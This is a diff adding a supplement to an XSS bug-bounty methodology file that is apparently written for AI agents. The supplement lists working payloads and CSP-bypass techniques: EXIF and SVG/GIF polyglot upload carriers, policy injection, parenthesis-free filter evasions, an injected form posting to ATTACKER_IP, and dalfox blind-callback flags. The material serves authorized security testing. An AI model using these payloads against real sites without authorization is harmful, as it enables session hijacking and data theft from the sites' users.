@@ -2,10 +2,10 @@
 class: xss
 kind: bug-bounty-methodology
 audience: ai-agent
-version: 1.0
-last-refresh: "2026-12-02"
-source: "authored to vault conventions; facts verified against upstream sources 2026-12-02"
-provenance: "upstream facts: PortSwigger Web Security Academy (cross-site scripting: reflected, stored, DOM-based; DOM-based vulnerabilities source/sink lists; content security policy; accessed 2026-12-02), OWASP Cross Site Scripting Prevention Cheat Sheet and DOM-based XSS Prevention Cheat Sheet (accessed 2026-12-02), MDN (Element.innerHTML, Content-Security-Policy script-src / require-trusted-types-for / trusted-types, Trusted Types API, Set-Cookie HttpOnly; accessed 2026-12-02), W3C CSP3 and Trusted Types specifications (accessed 2026-12-02), React (react.dev dangerouslySetInnerHTML), Angular (angular.dev security), Vue (vuejs.org template syntax v-html), Cure53 DOMPurify README, Heiderich et al. mXSS research (Cure53, 2013), hahwul/dalfox README (accessed 2026-12-02); corpus: 40 writeup files (marker-gated; internal coverage ledger)"
+version: 1.1
+last-refresh: "2026-12-15"
+source: "authored to vault conventions; facts verified against upstream sources 2026-12-02; supplement 1 2026-12-15: CSP-bypass deltas (policy injection, unsafe-eval, upload-to-allowed-origin), upload/EXIF carriers, filter-evasion families, tooling flags — rewritten from aw-junaid/bug-bounty methodology (MIT; accessed 2026-12-15; facts verified against primary advisories), additions-only"
+provenance: "upstream facts: PortSwigger Web Security Academy (cross-site scripting: reflected, stored, DOM-based; DOM-based vulnerabilities source/sink lists; content security policy; accessed 2026-12-02), OWASP Cross Site Scripting Prevention Cheat Sheet and DOM-based XSS Prevention Cheat Sheet (accessed 2026-12-02), MDN (Element.innerHTML, Content-Security-Policy script-src / require-trusted-types-for / trusted-types, Trusted Types API, Set-Cookie HttpOnly; accessed 2026-12-02), W3C CSP3 and Trusted Types specifications (accessed 2026-12-02), React (react.dev dangerouslySetInnerHTML), Angular (angular.dev security), Vue (vuejs.org template syntax v-html), Cure53 DOMPurify README, Heiderich et al. mXSS research (Cure53, 2013), hahwul/dalfox README (accessed 2026-12-02); corpus: 40 writeup files (marker-gated; internal coverage ledger); supplement 1 2026-12-15: aw-junaid/bug-bounty xss.md, csp.md, xss-cheatsheet.md, csp.md cheatsheet (MIT; accessed 2026-12-15) — deltas verified against n8n GHSA-2p9h-rqjw-gm92 (CVE-2026-27578), the PortSwigger WSA CSP page (policy injection via script-src-elem), and the dalfox CLI reference (-b/--blind, --blind-oob); additions-only"
 ---
 
 # Cross-Site Scripting (XSS) Methodology
@@ -541,3 +541,114 @@ report used.
   2026-12-02.
 - hahwul/dalfox README (subcommands, input auto-detection, detection
   modes) — github.com, accessed 2026-12-02.
+
+## Supplement (2026-12-15) — CSP bypass deltas, upload carriers, filter-evasion families
+
+Source: aw-junaid/bug-bounty methodology and cheatsheet files (XSS and
+CSP), rewritten, additions-only. The bulk of the source duplicates the
+phases above — context tables, blind seeding, reach mapping,
+Report-Only handling, the JSONP / open-redirect / `base-uri` /
+`object-src` / CDN-gadget CSP rows, and the strict nonce-policy shape —
+so this section carries only what survived a claim-by-claim diff. CSP
+facts are verified against the PortSwigger WSA CSP page (the policy-
+injection delta was left unmapped by the original ingest even though
+that page is cited) and n8n GHSA-2p9h-rqjw-gm92; tool flags against the
+dalfox CLI reference.
+
+1. **Locator probe.** `'';!--"<XSS>=&{()}` submitted into a parameter
+   exercises every breakout class at once — quote handling, comment
+   syntax, tag injection, entity parsing. View-source for `<XSS>` and
+   read which surrounding characters survived. It complements 0.1's
+   benign alphanumeric marker: run the marker first (it characterises
+   the filter without tripping it), the locator second.
+
+2. **EXIF-metadata seeding.** `exiftool -Artist='"><img src=1
+   onerror=alert(document.domain)>' image.jpg` — same for
+   `-Copyright`, `-Comment`, `-ImageDescription` — plants the payload
+   in metadata fields that gallery, profile, and asset-review views
+   render. The image itself passes content validation, so this reaches
+   render paths that filename and body checks never see; treat it as a
+   stored/blind carrier under 0.3's write/render discipline.
+
+3. **SVG and magic-byte polyglot uploads.** A script-bearing SVG
+   (`<svg xmlns="http://www.w3.org/2000/svg"><script>alert(1)
+   </script></svg>`, or an `onload` attribute) executes when the file
+   is opened directly or embedded via `<object>`/`<embed>`/`<iframe>`,
+   so a same-origin `image/svg+xml` upload link is origin-executing
+   XSS. It does **not** execute through `<img src>` — scripting is
+   disabled in the image context. GIF89a-prefixed script polyglots
+   (`GIF89a/*<svg/onload=alert(1)>*/=alert(1)//;`) defeat magic-byte
+   and extension validators, but execute only where the bytes are
+   later served into a script-executable context — verify the served
+   content type and the embedding element before claiming execution.
+
+4. **CSP rows missing from 3.2.** Four policy shapes the table does not
+   carry. `'unsafe-eval'` in `script-src` re-opens `eval`, the
+   `Function` constructor, and string-argument `setTimeout`, so
+   `eval(atob('...'))` bodies and `<svg><animate
+   onbegin=eval(...)>`-style vectors run. Scheme wildcards in
+   `script-src` (`https:`, `data:`) admit any origin of that scheme —
+   `<script src="data:text/javascript,PAYLOAD">` against a `data:`
+   allow. A policy delivered only through an HTML `<meta>` tag
+   (http-equiv CSP) still enforces, so check both delivery
+   paths before calling a header-absent page unprotected. A missing
+   `form-action` lets an injected `<form
+   action="https://ATTACKER_IP/">` carry any POSTed data off-origin
+   with no script at all — pair it with the dangling-markup class.
+
+5. **Upload-to-allowed-origin script placement.** `script-src 'self'`
+   (or any allowlisted host) plus a file upload on that origin makes
+   the uploaded file an allowed script source: `<script
+   src="/uploads/marker.png">`. The extension is irrelevant — script
+   execution follows the served bytes and type, not the filename.
+   Audit every allowlisted origin for an upload, a JSONP reflector
+   (parameter names `callback`, `jsonp`, `cb`, `function`), or a
+   served library gadget (AngularJS `ng-csp` expressions, the
+   Prototype.js `Template` class): one writable endpoint on one
+   allowed host voids the policy.
+
+6. **Policy injection (header reflection).** Where the response's CSP
+   embeds a reflected parameter — classically in `report-uri`, usually
+   the final directive — inject a semicolon plus your own directives.
+   `script-src` itself cannot be overwritten, but Chromium's
+   `script-src-elem` directive governs `<script>` elements separately
+   and does override it: an injected `; script-src-elem
+   'unsafe-inline'` re-enables element scripts while the original
+   `script-src` stands. (Grounded in PortSwigger's WSA page and its
+   policy-injection research.)
+
+7. **Content-type-denylist sandbox failure (n8n, CVE-2026-27578).** An
+   authenticated workflow author set a webhook response's content type
+   to `image/svg+xml` — absent from the denylist of types the
+   product's CSP sandbox applied to — and the SVG's script ran in the
+   product origin, enabling session hijack and account takeover.
+   Fixed in 2.10.1 / 2.9.3 / 1.123.22 (GHSA-2p9h-rqjw-gm92). The
+   class generalises: any mitigation that denylists content types
+   loses to browser MIME handling and sniffing quirks; allowlists are
+   the only stable form. Test every content type the endpoint will
+   actually emit, not just the one it advertises.
+
+8. **Parenthesis-free and encoded-call evasions.** Filters that strip
+   `()` fall to tagged-template invocation (``alert`1```) and to
+   `onerror=alert;throw 1` (the throw routes to the handler). Rebuild
+   banned identifiers at runtime with `eval(atob('...'))` or JS string
+   escapes (`\u0061lert`, `\x61lert`); in `href` slots the scheme
+   itself tolerates entity-encoded whitespace (`jav&#x09;ascript:`).
+   `<details open ontoggle=...>` auto-fires without interaction,
+   joining `autofocus`/`onfocus` in the no-click event set.
+
+9. **Parameter-mining pipeline.** Harvest historical URLs and their
+   parameters from web archives (waybackurls-class tools), mark which
+   parameters reflect and which characters survive (Gxss/kxss-class),
+   and discover unlinked parameters (Arjun/ParamSpider-class) before
+   piping the marked URLs to dalfox. Its CLI reference documents
+   `-b https://CALLBACK.example` — seeds a blind-XSS callback URL into
+   the scan — and `--blind-oob`, an interactsh-managed session whose
+   callbacks return as findings rather than requiring your own
+   listener.
+
+10. **Policy triage and callback tooling.** Google's CSP Evaluator
+    (csp-evaluator.withgoogle.com) mechanically flags the weak shapes
+    in 3.2 and items 4-6 from a pasted policy. A self-hosted
+    blind-XSS platform (ezXSS) is the standing alternative to hosted
+    beacons when callback data must stay private.
